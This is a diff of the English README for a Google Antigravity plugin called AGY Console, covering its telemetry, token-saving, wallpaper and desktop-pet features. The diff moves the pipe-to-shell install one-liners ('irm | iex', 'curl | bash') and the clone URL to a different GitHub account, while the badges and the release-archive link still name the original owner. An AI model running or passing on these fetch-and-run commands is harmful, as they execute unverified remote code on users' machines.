@@ -1,18 +1,17 @@
 <div align="center">
   <img src="assets/logo.svg" width="76" height="76" alt="AGY Console Logo" />
   <h1>AGY Console (<code>agy-monitor</code>)</h1>
-  <p><strong>把 Antigravity 改造成集「省 81% 接力额度 · 实时配额遥测 · 整机透明壁纸 · 12 套发光输入框 · AI 桌宠 · 4 档防封与多号热切」于一体的全能控制台</strong></p>
+  <p><strong>Turn Google Antigravity into an All-in-One Telemetry HUD, 81% Token-Saving Workflow Engine, Custom Wallpaper Studio &amp; AI Desktop Pet</strong></p>
   <p>
-    <a href="https://github.com/aishadiaodeqishui/agy-monitor/releases/latest"><img src="https://img.shields.io/github/v/release/aishadiaodeqishui/agy-monitor?label=Release&color=2563eb" height="20" alt="Release" /></a>
+    <a href="https://github.com/imsystemvsc/agy-monitor/releases/latest"><img src="https://img.shields.io/github/v/release/aishadiaodeqishui/agy-monitor?label=Release&color=2563eb" height="20" alt="Release" /></a>
     <a href="https://github.com/aishadiaodeqishui/agy-monitor/stargazers"><img src="https://img.shields.io/github/stars/aishadiaodeqishui/agy-monitor?label=Stars&color=f59e0b" height="20" alt="Stars" /></a>
     <a href="LICENSE"><img src="https://img.shields.io/github/license/aishadiaodeqishui/agy-monitor?label=License&color=16a34a" height="20" alt="MIT License" /></a>
     <img src="https://img.shields.io/badge/Zero_Dependencies-Pure_Node.js_%3E%3D22.5-0f766e" height="20" alt="Zero Dependencies Node >= 22.5" />
     <img src="https://img.shields.io/badge/Platform-Windows%20%7C%20macOS%20%7C%20Linux%20%7C%20WSL2%20%7C%20SSH-475569" height="20" alt="Platform" />
   </p>
   <p>
-    <strong>简体中文</strong> |
+    <strong>English</strong> |
     <a href="docs/README_ZH_TW.md">繁體中文</a> |
-    <a href="README_EN.md">English</a> |
     <a href="docs/README_FR.md">Français</a> |
     <a href="docs/README_JA.md">日本語</a> |
     <a href="docs/README_KO.md">한국어</a> |
@@ -25,475 +24,204 @@
     <a href="docs/README_TH.md">ไทย</a>
   </p>
   <p>
-    <a href="#为什么选择-agy-console">核心亮点</a> ·
-    <a href="#10-秒一键安装">快速安装</a> ·
-    <a href="#界面与动图演示">动图演示</a> ·
-    <a href="#五大核心模块">功能全景</a> ·
-    <a href="#默认设置与自动保存">默认配置</a> ·
-    <a href="#版本更新日志changelog">更新日志</a> ·
-    <a href="#社区支持与反馈">社区反馈</a>
+    <a href="#why-agy-console">Highlights</a> ·
+    <a href="#10-second-install">Install</a> ·
+    <a href="#visual-tour--live-demos">Live Demos</a> ·
+    <a href="#feature-overview">Features</a> ·
+    <a href="#defaults--auto-save">Defaults</a> ·
+    <a href="#release-changelog">Changelog</a> ·
+    <a href="#community--support">Community</a>
   </p>
 </div>
 
 <p align="center">
-  <img src="docs/demos/hero-demo.webp" alt="AGY Console 实时主题切换、氛围特效、发光输入框与 AI 桌宠演示" width="100%" />
+  <img src="docs/demos/hero-demo.webp" alt="AGY Console live theme switching, ambient effects, glowing composer, and AI desktop pet demo" width="100%" />
 </p>
 
-> **零外部 npm 依赖 · 默认「禁中高危」零侵入安全模式（不改动 `app.asar`、不读取外部 OAuth）**，开箱即用且配置实时保存；也支持在「其他」页按需解锁 4 档防封策略、免重启多账号热切、宿主深度汉化与原生持久美化。
+> **Zero external npm dependencies · Safe non-invasive mode by default** (does not modify `app.asar` or touch external OAuth credentials). Settings auto-save locally, with 4-tier protection policies and opt-in advanced customization unlocked only after explicit user confirmation.
 
 ---
 
-## 为什么选择 AGY Console？
+## Why AGY Console?
 
-- **真省额度（多项长会话实测支撑）**：
-  - **上下文优化**：通过增量差量读取、检索结果提纯、测试输出折叠与状态账本钉死，132 轮真实长会话回放单窗净省 **226 KB（88K–90K tokens，动态上下文降 26%–27%）**。
-  - **跨窗接力（`sessionHandoff`）**：56.4 MB / 391 轮主会话实测，新窗接力**节省 81.1%（5.3×）额度**、上下文轻 **5.5×（34.6K vs 188.5K）**。
-  - **首字优化（`ttftBoost`）**：粘贴或拖拽大图/录屏/音频时自动原地无损瘦身，4 张 2.5K 截图实测平均首字延迟 **9.76s → 5.65s（-42.1%）**，录屏实测 **17.43 MB → 0.52 MB（-97%）**。
-- **颜值天花板（全套视觉自定义引擎）**：
-  - **整机透明壁纸**：内置 5 套高清壁纸（默认「星海夜行电车」）及自定义上传，适配 Antigravity 2.0 三层原生视图，**子 Agent 操作内置浏览器自动精准挖空不白屏**。
-  - **12 套发光输入框 + 7 套氛围特效**：内置「科技蓝金 / 机械键盘 / 霓虹红蓝 / 赛博流光 / 极光边框」等 12 套风格及 AI 一键定制，搭配「初雪微寒 / 落樱纷飞 / 细雨微光 / 夏夜流萤 / 秋日枫叶 / 极光流星 / 数字矩阵」纯 CSS GPU 合成特效。
-- **可插拔 AI 桌宠工作室**：
-  - 独立透明悬浮进程（关闭时零后台占用），内置「Gemini 猫娘」等 6 轨序列帧桌宠，实时弹出 `{in}/{out}/{tps}/{5h}/{7d}` 与多行进度气泡，支持 `60%~500%` 缩放、游戏鼠标穿透锁定与 Gemini 自动生图做动画。
-- **全链路安全护栏与跨设备工作流**：
-  - 本地毫秒级防误删护栏（硬拦截 `rm -rf /` / `irm | iex` / 提交前明文密钥泄漏）、代理防送中出口地区体检、DPAPI 硬件加密多号热切、`.agysess.zip` 跨机无损迁移会话、`agym` CLI / Web 控制台，以及飞书/企业微信/钉钉/Bark 离桌烧额推送。
+- **Proven Token & Latency Savings**:
+  - **Context Optimizer**: Incremental delta reads, search distillation, check folding, and state ledger anchoring save **~226 KB (88K–90K tokens, -26% to -27% dynamic context)** in a 132-turn benchmark replay.
+  - **Cross-Window Handoff (`sessionHandoff`)**: Tested on a 56.4 MB / 391-turn session — **cuts handoff token usage by 81.1% (5.3×)** and trims new-window context size by **5.5× (34.6K vs 188.5K)**.
+  - **Media TTFT Compression (`ttftBoost`)**: Automatically optimizes pasted/dropped images, screen recordings, and audio before ingestion — cutting 2.5K multi-image TTFT by **42.1% (9.76s → 5.65s)** and shrinking a 17.43 MB video capture to **0.52 MB (-97%)**.
+- **Full-Stack Visual Studio**:
+  - **Window Wallpapers + Browser Cutout**: 5 built-in HD wallpapers (custom uploads supported) with real-time `clip-path` viewport cutouts so Antigravity 2.0's built-in subagent browser stays sharp and never blanks out.
+  - **12 Glowing Input Styles + 7 Ambient Effects**: Style the composer and every attached popover (`/`, `@`, model pickers), paired with pure-CSS GPU-composited Snow, Sakura, Rain, Fireflies, Maple Leaves, Aurora Meteors, and Digital Matrix effects.
+- **Pluggable 6-Track AI Desktop Pet**:
+  - Transparent companion process (zero overhead when disabled) featuring 6-track sprite animations, live `{in}/{out}/{tps}/{5h}/{7d}` status bubbles, `60%–500%` scaling, click-through lock for gaming, and built-in MCP + Gemini sprite-sheet generator.
+- **Local Safety & Multi-Device Power Tools**:
+  - Millisecond local `PreToolUse` guard against `rm -rf` / secret leaks, export-region proxy risk checks, local `DPAPI`/Keychain/AES-256-GCM multi-account vault (opt-in), `.agysess.zip` cross-OS session migration, `agym` CLI & Web UI, and Feishu/WeCom/DingTalk/Bark alerts.
 
 ---
 
-## 10 秒一键安装
+## 10-Second Install
 
-> **前置环境**：仅需 **Node.js >= 22.5.0**（Windows 双击安装器检测到缺失时会自动提示通过 `winget` 一键安装）。
+> **Prerequisite**: **Node.js >= 22.5.0** (the Windows installer automatically offers one-click installation via `winget` if missing).
 
-### 方式一：终端一行命令安装（推荐 · 最快）
+### Option 1: One-Line Terminal Install (Fastest)
 
-- **Windows (PowerShell)**：
+- **Windows (PowerShell)**:
   ```powershell
-  irm https://raw.githubusercontent.com/aishadiaodeqishui/agy-monitor/main/scripts/install.ps1 | iex
+  irm https://raw.githubusercontent.com/imsystemvsc/agy-monitor/main/scripts/install.ps1 | iex
   ```
-- **macOS / Linux**：
+- **macOS / Linux**:
   ```bash
-  curl -fsSL https://raw.githubusercontent.com/aishadiaodeqishui/agy-monitor/main/install.sh | bash
+  curl -fsSL https://raw.githubusercontent.com/imsystemvsc/agy-monitor/main/install.sh | bash
   ```
 
-### 方式二：下载 Release 压缩包，双击即装
+### Option 2: Release Archive (Zero CLI Required)
 
-1. 前往 [Releases 最新版本页面](https://github.com/aishadiaodeqishui/agy-monitor/releases/latest) 下载 `agy-monitor-v*.zip` 并解压到任意目录。
-2. 运行安装器：
-   - **Windows**：直接双击根目录 **`install.cmd`**
-   - **macOS / Linux**：终端进入解压目录执行 `chmod +x install.sh && ./install.sh`
-3. 打开 **Antigravity** -> 左侧 **Customizations -> Plugins** -> 打开 **「AGY 控制台 (`agy-monitor`)」** 开关即可使用！
+1. Download `agy-monitor-v*.zip` from [Latest Releases](https://github.com/aishadiaodeqishui/agy-monitor/releases/latest) and extract it anywhere.
+2. Run the installer:
+   - **Windows**: Double-click **`install.cmd`**
+   - **macOS / Linux**: `chmod +x install.sh && ./install.sh`
+3. Open **Antigravity** -> **Customizations -> Plugins** -> toggle **AGY Console (`agy-monitor`)** ON.
 
-### 方式三：Git Clone 安装（开发者）
+### Option 3: Git Clone (Developers)
 
 ```bash
-git clone https://github.com/aishadiaodeqishui/agy-monitor.git
+git clone https://github.com/imsystemvsc/agy-monitor.git
 cd agy-monitor
 node scripts/install.mjs
 ```
 
 ---
 
-## 界面与动图演示
+## Visual Tour & Live Demos
 
 <table>
   <tr>
-    <th width="50%">撞色主题与 5 套整机透明壁纸实时切换</th>
-    <th width="50%">12 套发光输入框与 7 套动态氛围特效</th>
+    <th width="50%">Live Theme Engine &amp; Full-Window Wallpapers</th>
+    <th width="50%">12 Composer Styles &amp; 7 Ambient Effects</th>
   </tr>
   <tr>
     <td>
-      <img src="docs/demos/demo-themes-wallpapers.webp" alt="撞色主题与整机壁纸实时切换演示" width="100%" />
-      <p>内置 5 套撞色主题 + 6 项核心色实时微调，支持明暗自动反色；内置 5 张精选壁纸并支持上传自定义图片、透明度/模糊/暗度/圆角调节及内置浏览器精准挖空。</p>
+      <img src="docs/demos/demo-themes-wallpapers.webp" alt="Live contrast themes and full-window wallpaper switching" width="100%" />
+      <p>Switch between 5 curated themes with 6 customizable accent channels and auto light/dark inversion, plus 5 HD wallpapers with blur/opacity/darkness/radius sliders and automatic browser cutouts.</p>
     </td>
     <td>
-      <img src="docs/demos/demo-composer-ambient.webp" alt="12 套发光输入框风格与 7 套氛围特效演示" width="100%" />
-      <p>12 套输入框风格覆盖 `/`、@、模型面板等全部附着浮窗；7 套零 rAF 纯 CSS GPU 氛围特效（初雪、落樱、细雨、流萤、枫叶、极光、数字矩阵）支持控制台/窗口/输入框/全屏 4 域勾选。</p>
-    </td>
-  </tr>
-  <tr>
-    <th>6 轨透明 AI 桌宠（60%~500% 缩放 & 穿透锁定）</th>
-    <th>满配效果实拍（初雪屋檐 + 星海夜行电车 + 160% 桌宠）</th>
-  </tr>
-  <tr>
-    <td>
-      <img src="docs/demos/demo-desktop-pet.webp" alt="透明 AI 桌宠右键菜单、缩放与拖拽演示" width="100%" />
-      <p>自动跟随宿主主题的 WPF/Swift 独立右键菜单，支持 <code>60%~500%</code> 实时缩放、自由拖拽回弹、桌面漫步与游戏防误触鼠标穿透（悬停头顶 🔒 图标一键解锁）。</p>
-    </td>
-    <td>
-      <img src="docs/demos/pet-cover.jpg" alt="初雪屋檐发光输入框与星海夜行电车全屏效果" width="100%" />
-      <p>满配日常编码视图：底部 Shadow DOM 双环配额与实时 <code>tok/s</code> / 缓存命中指示条，搭配初雪屋檐输入框、星海夜行电车整机壁纸与猫咪助手。</p>
+      <img src="docs/demos/demo-composer-ambient.webp" alt="12 glowing composer styles and 7 ambient particle effects" width="100%" />
+      <p>12 built-in input themes (synchronized across <code>/</code>, <code>@</code>, and model popovers) paired with zero-rAF CSS GPU ambient overlays scoped independently to Console, Window, Composer, or Fullscreen.</p>
     </td>
   </tr>
   <tr>
-    <th>通用（上下文饼图 · 5h/周双环配额 · 53 周热力图）</th>
-    <th>美化工作台 & 原生 HUD 输入框状态条</th>
+    <th>Pluggable AI Desktop Pet (60%–500% Scale &amp; Click-Through)</th>
+    <th>Full Setup Showcase (Snowy Eaves + Starry Train + Pet)</th>
   </tr>
   <tr>
     <td>
-      <img src="https://github.com/user-attachments/assets/f45a5312-cacb-4816-a047-f77c683f0cf0" alt="通用遥测、配额与会话面板" width="100%" />
-      <p>实时拆解上下文构成、53 周用量热力图、四池配额明细与共享预算估算、单次请求真实返回模型核验及 CSV 账单导出。</p>
+      <img src="docs/demos/demo-desktop-pet.webp" alt="Desktop pet context menu, scaling, drag physics, and click-through lock" width="100%" />
+      <p>Theme-synced native WPF/Swift context menu with <code>60%–500%</code> live zoom, pendulum drag physics, autonomous desktop roaming, and non-focus hover 🔒 unlock when click-through is enabled.</p>
     </td>
     <td>
-      <img src="https://github.com/user-attachments/assets/d69f30ed-d0e4-417b-889b-2e02ed64dec6" alt="美化工作台与原生 HUD 状态条" width="100%" />
-      <p>Apple 极简新版与经典旧版双界面风格无损切换；提供方案一（贴背透明）、方案二（CDP 纯 CSS）与方案三（原生持久锐利注入）三档美化通道。</p>
+      <img src="docs/demos/pet-cover.jpg" alt="Snowy eaves input box with Night Train wallpaper and desktop pet" width="100%" />
+      <p>Daily coding view featuring the Shadow DOM twin-ring quota &amp; live <code>tok/s</code> HUD bar, frosty eave composer styling, full-window backdrop, and scaled Gemini Neko companion.</p>
     </td>
   </tr>
   <tr>
-    <th>掌握（多 Agent 主次协作关系拓扑网）</th>
-    <th>掌握（类 Codex 多轮操作历程与自动折叠）</th>
+    <th>General (Context Breakdown, 5h/7d Rings &amp; 53-Week Heatmap)</th>
+    <th>Theme Studio &amp; Native HUD Bar</th>
   </tr>
   <tr>
     <td>
-      <img src="https://github.com/user-attachments/assets/2294b5e6-d128-41d6-96fe-4483f32cc8af" alt="多 Agent 协作关系拓扑" width="100%" />
-      <p>自动解析本地 <code>subagents / swarm / messages</code>，可视化呈现左主右次协作拓扑、主次往来箭头与未读翠绿/已读灰状态环。</p>
+      <img src="https://github.com/user-attachments/assets/f45a5312-cacb-4816-a047-f77c683f0cf0" alt="Telemetry, 5h/weekly quota rings, and session panel" width="100%" />
+      <p>Real-time context breakdown, 53-week token heatmap, 4-pool quota breakdown with shared-budget estimator, upstream <code>model_id</code> verification, and CSV export.</p>
     </td>
     <td>
-      <img src="https://github.com/user-attachments/assets/3806cd89-9ad9-4fb1-9163-c2bfa0466fb5" alt="类 Codex 历程详情" width="100%" />
-      <p>多轮完整历程自动折叠分组（运行命令 / 编辑文件 <code>+add -del</code> / 读取 / 检索 / 协同），命令旁支持一键对比 Diff、安全撤回及「金鱼复审」。</p>
+      <img src="https://github.com/user-attachments/assets/d69f30ed-d0e4-417b-889b-2e02ed64dec6" alt="Theme studio and native HUD" width="100%" />
+      <p>Lossless switching between Apple Minimal and Classic UI themes, with 3 backdrop modes: zero-intrusion overlay (default), CDP CSS, and persistent native injection.</p>
+    </td>
+  </tr>
+  <tr>
+    <th>Mastery (Multi-Agent Collaboration Graph)</th>
+    <th>Mastery (Codex-Style Action Timeline)</th>
+  </tr>
+  <tr>
+    <td>
+      <img src="https://github.com/user-attachments/assets/2294b5e6-d128-41d6-96fe-4483f32cc8af" alt="Multi-agent topology graph" width="100%" />
+      <p>Parses local <code>subagents / swarm / messages</code> to map parent-child topology, message arrows, and unread/idle completion rings.</p>
+    </td>
+    <td>
+      <img src="https://github.com/user-attachments/assets/3806cd89-9ad9-4fb1-9163-c2bfa0466fb5" alt="Codex-style agent timeline" width="100%" />
+      <p>Grouped collapsible action blocks (commands, file diffs <code>+add -del</code>, reads, searches) with one-click snapshot rollback and fresh-context "Goldfish" diff review.</p>
     </td>
   </tr>
 </table>
 
-### 实测省额与提速基准
+### Measured Optimization Benchmarks
 
 <table>
   <tr>
-    <th width="33.3%">上下文优化（省 26%–27%）</th>
-    <th width="33.3%">跨窗接力（省 81.1% 额度）</th>
-    <th width="33.3%">音视频/图片首字提速（-42.1%）</th>
+    <th width="33.3%">Context Optimizer (-26% to -27%)</th>
+    <th width="33.3%">Session Handoff (-81.1% Tokens)</th>
+    <th width="33.3%">Media Compression (-42.1% TTFT)</th>
   </tr>
   <tr>
-    <td><img src="assets/boost_context_benchmark.jpg" alt="上下文优化实测对比" width="100%" /></td>
-    <td><img src="assets/boost_handoff_benchmark.jpg" alt="跨窗接力实测对比" width="100%" /></td>
-    <td><img src="assets/boost_ttft_benchmark.jpg" alt="首字响应优化实测对比" width="100%" /></td>
+    <td><img src="assets/boost_context_benchmark.jpg" alt="Context optimization benchmark" width="100%" /></td>
+    <td><img src="assets/boost_handoff_benchmark.jpg" alt="Session handoff benchmark" width="100%" /></td>
+    <td><img src="assets/boost_ttft_benchmark.jpg" alt="TTFT compression benchmark" width="100%" /></td>
   </tr>
 </table>
 
 ---
 
-## 一眼看懂：核心能力矩阵
+## Feature Overview
 
-| 能力维度 | AGY Console (`agy-monitor`) |
-| :--- | :--- |
-| **配额与遥测** | 免配置本地直连/CLI 被动双通道 · Gemini & GPT/Claude 双环 `5h/7d` 看板 · 四池明细与续航估算 · 共享预算估算 · **53 周热力图** · **真实上游 `model_id` 拆账** · CSV 导出 |
-| **省额与提速** | **上下文优化 (-26%~27%)** · **跨窗接力 (-81.1%)** · **图片/录屏/音频自动压缩 (-42.1% TTFT)** · 缓存掉底 8 类精准归因 · 过期预警 · 外审 429 看板 |
-| **多 Agent 掌握** | 主次协作拓扑图 · 类 Codex 操作折叠历程 · **「金鱼复审」零上下文红队 Diff 审查** · 命令快照一键对比/撤回 · 改后未测提醒 & 连错熔断 · 双模式进度汇报 |
-| **界面与美学** | **5 套整机壁纸（2.0 内置浏览器挖空不白屏）** · **12 套发光输入框 + AI 定制** · **7 套氛围特效** · 深度中文汉化 v2 · 极简新版/经典旧版切换 |
-| **AI 桌宠扩展** | 可插拔零耦合 · 内置「Gemini 猫娘」等造型 · **6 轨帧动画 + 实时额度气泡** · `60%~500%` 缩放 · 游戏鼠标穿透 · **MCP + Gemini 自动生图制帧** |
-| **多账号与迁移** | Windows DPAPI / macOS 钥匙串 / Linux AES-256-GCM 加密 · OAuth PKCE 一键授权 · 免重启高危热切 · 耗尽自动切号 · **`.agysess.zip` 跨设备无损迁移** |
-| **安全与远程** | **4 档防封策略（默认「禁中高危」）** · `rm -rf` / 提交前密钥硬拦截 · **代理防送中地区检测** · `Ctrl+K` 全文搜索 · 飞书/企微/钉钉/Bark 推送 · `agym` CLI & Web |
+- **General (Telemetry, Quotas & Cross-Device Transfer)**: Context pie/ring chart (`256k / 512k / 1M`) + Top 5 bloat hotspots, 53-week activity heatmap, 8-category Prompt Cache drop attribution, upstream `model_id` & safety-review separate cost tracking, 4-pool quota breakdown + shared-budget estimator, `Ctrl+K` full-history search, and cross-OS `.agysess.zip` session export/import.
+- **Mastery (Multi-Agent Topology & Safety Guards)**: Live subagent/swarm graph, Codex-style grouped timeline with inline lightbox, one-click command diff/rollback (`shellSnapshot`), zero-history "Goldfish" red-team diff review, untested-edit reminders, local `rm -rf` / secret-push blocker (`dangerGuard`), and dual-mode scheduled progress summaries.
+- **Appearance (Themes, Wallpapers & Composer Studio)**: 5 contrast themes + 6 color channels, 5 built-in wallpapers + browser cutout engine, 12 glowing composer styles + AI style creator MCP, 7 CSS ambient particle effects, and reversible host localization (`host_i18n`).
+- **Accounts (Opt-In Encrypted Vault)**: Hardware-backed storage (Windows DPAPI, macOS Keychain, Linux AES-256-GCM), official browser PKCE OAuth, compliant local quota sync, optional hot-swap without restart, and quota-exhaustion auto-switch + reset auto-resume.
+- **Desktop Pet (Pluggable Extension)**: Self-contained inside [`sidecars/agy_monitor/extensions/desktop_pet/`](sidecars/agy_monitor/extensions/desktop_pet/README.md) (removable with `AGY_DISABLE_EXTENSIONS=1`), featuring 6 animation tracks, 144-frame downloadable Gemini Neko pack, and [`agy-monitor_desktop_pet_mcp`](mcp_config.json) + [`desktop-pet-animator`](skills/desktop-pet-animator/SKILL.md) for AI-generated sprite sheets.
+- **CLI Companion (`agym`)**: Zero-dependency CLI supporting `status`, `usage --drops`, `watch`, `boost`, `accounts`, `statusline`, `cdp`, and standalone `web` console over SSH.
 
 ---
 
-## 五大核心模块
+## Defaults & Auto-Save
 
-### 1. 通用（Telemetry, Sessions & Transfer）
-- **实时上下文饼图 & 热点 Top 5**：支持单色圆环与彩色饼图一键切换（`256k / 512k / 1M` 上限），直击最占上下文的对话或工具输出，一键复制 `/compact`。
-- **53 周热力图 & 8 类缓存掉底归因**：按今日/7天/30天及真实上游 `upstream_model` 统计用量，将安全审查消耗拆为独立行不污染主账单；精准定位对话压缩/切模型/空闲过期/节点穿透等 8 类缓存失效原因。
-- **跨设备会话迁移（`.agysess.zip`）**：支持 Windows / macOS / Linux 跨端打包导出与导入，自动完成 SQLite WAL 落盘校验、项目映射与子代理父子链重映射。
-- **Prompt 规则管理 & `Ctrl+K` 全文搜索**：支持自定义 `.md` 规则预设管理、内联预览与导入前风控校验；`Ctrl+K` 检索全部历史命令、代码块与对话。
+Every UI adjustment saves automatically to `~/.gemini/antigravity/plugin_data/agy-monitor/` and persists across upgrades:
 
-### 2. 掌握（Multi-Agent Mastery & Boost）
-- **主次协作网络 & 类 Codex 历程**：左主右次实时关系网，多轮操作流自动折叠与内联图片灯箱预览；左侧项目标题栏显示最近活跃时间角标（全中文 `刚刚 / X分钟 / X小时 / X天`）。
-- **本地 Diff「金鱼复审」& 命令快照撤回**：一键派生零聊天历史的独立只读子代理，聚焦逻辑回归/边界竞态/安全密钥/过度设计 4 项清单审查；每条写盘命令支持直接对比 Diff 并安全撤回。
-- **工程纪律 & 本地防误删护栏**：追踪源码改后是否实测并熔断连错循环；毫秒级硬拦截毁灭性命令并在 `git commit`/`push` 时自动扫描明文密钥与 `.env`。
-- **双模式定时总结（默认关闭）**：支持「自身模型低思维」与「第三方 OpenAI / Anthropic 接口」自动汇报进度。
+- **Protection Policy**: Defaults to **Block Medium/High Risk** (multi-account OAuth/switching, `app.asar`/CDP injection, and TUN-free proxy remain locked & greyed out; official binaries stay untouched).
+- **General / Mastery / Appearance / Pet**: English (default, switchable to Simplified Chinese in one click), `512k` context window, auto-follow latest session, scheduled summaries off by default, Daybreak theme, overlay backdrop (`25%` opacity), and Desktop Pet off by default (zero background process).
 
-### 3. 美化（Theme, Wallpaper & Composer Studio）
-- **5 套撞色主题 + 6 色自由定制**：支持随宿主浅色/深色自动反色，浅色模式配备瓷白玻璃柔光层防止暗色壁纸看不清。
-- **3 档整机壁纸方案**：默认开启零侵入 **方案一（贴背透明）**；在「其他」页调低防封等级后可解锁 **方案二（CDP 纯 CSS）** 与 **方案三（原生持久锐利注入，可一键还原备份）**，完整兼容 Antigravity 2.0 内置浏览器挖空透传。
-- **12 套输入框风格 + 7 套氛围特效**：覆盖全部 `/`、`@`、模型选择悬浮菜单，支持 MCP 工具让 AI 自动帮你写新输入框 CSS 样式。
+## Upgrade, Uninstall & Build
 
-### 4. 账号（Multi-Account Hub）
-- **硬件级安全保险库**：Windows 原生 DPAPI、macOS 系统钥匙串、无桌面 Linux 采用 AES-256-GCM 加密。
-- **多种安全入库 & 四池共享预算**：支持一键捕获当前登录号、浏览器官方 PKCE OAuth 授权及 JSON 批量导入；支持家庭/团队共享账号的本地占比估算与预警。
-- **按需无感切号 & 重置自动续跑**：默认安全锁定；解锁后支持免重启原地热切、耗尽自动切最高余量账号，以及单账号撞限后静默盯倒计时自动唤醒续跑。
+- **Upgrade**: Re-run `install.cmd` / `./install.sh` / `node scripts/install.mjs` or use the in-app changelog modal.
+- **Uninstall**: Use the **Uninstall** button at the bottom of the **Other** tab (restores `app.asar`, cleans CDP/statusLine hooks, keeps personal configs by default), or run `uninstall.cmd` / `./uninstall.sh` / `node scripts/uninstall.mjs --purge-data`.
+- **Developer Commands**: `npm test` (zero-dependency unit tests) · `npm run sync` (sync to local Antigravity plugins dir) · `npm run pack` (build standalone release ZIP in `dist/`).
 
-### 5. 桌宠（Desktop Pet Studio · 可插拔扩展）
-- **零耦合插件化**：全部源码收拢于 [sidecars/agy_monitor/extensions/desktop_pet/](sidecars/agy_monitor/extensions/desktop_pet/README.md)，关闭即零进程，设 `AGY_DISABLE_EXTENSIONS=1` 或删目录即完全移除。
-- **6 轨动画 & AI 生图制帧**：内置 3 款主题色矢量萌宠 + 按需拉取的 144 帧「Gemini 猫娘」，接入 [`agy-monitor_desktop_pet_mcp`](mcp_config.json) 与 [`desktop-pet-animator`](skills/desktop-pet-animator/SKILL.md) 技能可直接用 Gemini 生图自动切帧抠图。
+---
 
 <details>
-<summary>点击查看：掌握内联图片预览与历史状态栏指引截图</summary>
+<summary><strong>Release Changelog (v1.0.0 – v1.6.1)</strong></summary>
 
-| 通用面板 + 底部圆环 HUD + 整机壁纸 | 掌握页类 Codex 历程详情 + 跳转会话 |
-| :---: | :---: |
-| ![v1.0.8 通用面板与输入框 HUD](docs/screenshots/v1.0.8-general-split.jpg) | ![v1.0.8 掌握页历程详情](docs/screenshots/v1.0.8-mastery-detail.jpg) |
-| 点击圆环自由勾选显示项 | 悬停「如何打开 AGY 控制台」图解指引 |
-| ![v1.0.7 底部状态栏配置弹窗](docs/screenshots/v1.0.7-hud-popover.png) | ![v1.0.7 如何打开 AGY 控制台指引](assets/open_console_guide.jpg) |
+- **v1.6.1 (2026-12-11)**: Fix Issue #19 (Windows detached WMI/Task Scheduler `app.asar` apply worker bypassing Electron Job kill, Classic UI hydration fallback, non-default composer tooltip/popover tint leak, GPU auto-pause on blur), responsive narrow-topbar wrap, and cross-conversation real-time UI sync.
+- **v1.6.0 (2026-12-10)**: Cross-device `.agysess.zip` session export & import (SQLite WAL checkpoint, 2 MB chunked upload, project/subagent chain remapping) + Antigravity 2.0 `clip-path` browser-hole cutout so built-in subagent browser stays visible under wallpapers.
+- **v1.5.9 (2026-12-09)**: Global Rules custom preset manager modal, inline rename/delete, Markdown preview, and overwrite-on-same-name import.
+- **v1.5.8 (2026-12-08)**: Opt-in 4-pool Shared Budget local estimator (PR #18) + single-pass SQLite scan reuse.
+- **v1.5.7 (2026-12-07)**: Full light-mode visual polish (OKLCH/sRGB adaptive HUD, ceramic-white wallpaper scrim, PR #14 seam fix) & context chart style toggle.
+- **v1.5.6 (2026-12-06)**: Opt-in high-risk hot-swap without restart & dark tooltip shadow fix under wallpaper mode.
+- **v1.5.5 (2026-12-06)**: Full macOS & Linux/SSH headless support, `agym` CLI & web console, 8-category Prompt Cache drop attribution, and 51% lighter boost rules.
+- **v1.5.0 (2026-12-06)**: "Goldfish" zero-history local Diff review, untested-edit reminder & error circuit breaker, pre-commit secret leak scanner, and plugin startup overhead audit.
+- **v1.4.0 – v1.4.9 (2026-12-01 – 12-05)**: Context optimizer (-26%–27%), TTFT image/video/audio compression (-42.1%), 7 CSS ambient effects, 12 composer styles + AI creator, 53-week heatmap, `Ctrl+K` search, sandbox memory, nested rules, proxy region risk check, `shellSnapshot` rollback, Feishu/WeCom/DingTalk/Bark alerts, and Apple Minimal UI overhaul.
+- **v1.0.0 – v1.3.9 (2026-11-20 – 12-01)**: Initial open-source release, telemetry & quota rings, multi-agent Mastery graph, DPAPI multi-account vault, pluggable 6-track AI Desktop Pet (Win WPF & macOS Swift), 4-tier anti-ban guard, and cross-window handoff (-81.1% tokens).
 
-<img width="720" alt="v1.0.3 掌握页内联图片预览" src="docs/screenshots/v1.0.3-inline-images.jpg" />
+*(Open the **Changelog** modal in AGY Console for the full version-by-version release notes.)*
 
 </details>
 
 ---
 
-## 默认设置与自动保存
+## Compliance & Disclaimer
 
-首次安装即自动启用以下默认配置，**你在界面中的所有改动都会实时保存到 `~/.gemini/antigravity/plugin_data/agy-monitor/`，升级不丢失**：
+- **Non-Invasive by Default**: Initial installs run in **Block Medium/High Risk** inside `~/.gemini/config/plugins/agy-monitor` without modifying Antigravity binaries (`app.asar`), host `config.json`, external OAuth tokens, or network traffic.
+- **Opt-In Risk Notice**: Unlocking multi-account OAuth/switching (`6(a)`, `6(c)`) or persistent `app.asar` / CDP / proxy injection (`6(b)`) touches [Google Antigravity Terms of Service Section 6](https://antigravity.google/terms/) and requires explicit confirmation inside the plugin UI. All credentials remain strictly local; users assume full responsibility for opting out of the default safe mode.
 
-- **防封默认**：默认 **「禁中高危」**（灰显禁用多账号 OAuth/切号、宿主 `app.asar`/CDP 注入与免 TUN 代理，不改动官方安装目录，保留本机官方额度）；老用户已保存配置不受影响
-- **通用**：简体中文、512k 上下文窗口上限、自动跟随最新会话
-- **掌握**：定时总结默认关闭（可随时一键开启「自身模型」或「第三方模型」）、操作分组默认收起
-- **美化**：极昼原版配色、壁纸「星海夜行电车」（透明度 100% / 模糊 0px / 暗度 0% / 圆角 10px / 铺满裁剪）、零侵入方案一贴背透明（透显度 25%）与旧版浮窗状态栏开启
-- **桌宠**：默认关闭（关闭时零后台进程），开启后支持 `60%~500%` 缩放、自主漫步与每轮 Token/额度弹出气泡
-- **CLI 伴侣**：安装后终端自带 `agym` / `agy-monitor` 命令（支持 `status` / `usage --drops` / `watch` / `boost` / `accounts` / `statusline` / `web`）
+## Community & Support
 
----
-
-## 升级与卸载
-
-- **升级**：重新运行 `install.cmd` / `./install.sh` / `node scripts/install.mjs`（或在控制台顶栏更新弹窗内一键升级），个人配置与规则完整保留。
-- **卸载**：
-  - **面板一键卸载**：「其他」页底部点击 **「卸载」**，自动还原 `app.asar`、清理 CDP 与状态栏并卸载插件（默认保留配置与壁纸）。
-  - **手动脚本卸载**：Windows 双击 **`uninstall.cmd`**，macOS / Linux 运行 `./uninstall.sh`；如需彻底清除数据，执行 `node scripts/uninstall.mjs --purge-data`。
-
-## 开发与打包发布
-
-```bash
-# 运行全量单元测试（零外部依赖）
-npm test
-
-# 同步当前源码到本机 Antigravity 插件目录
-npm run sync
-
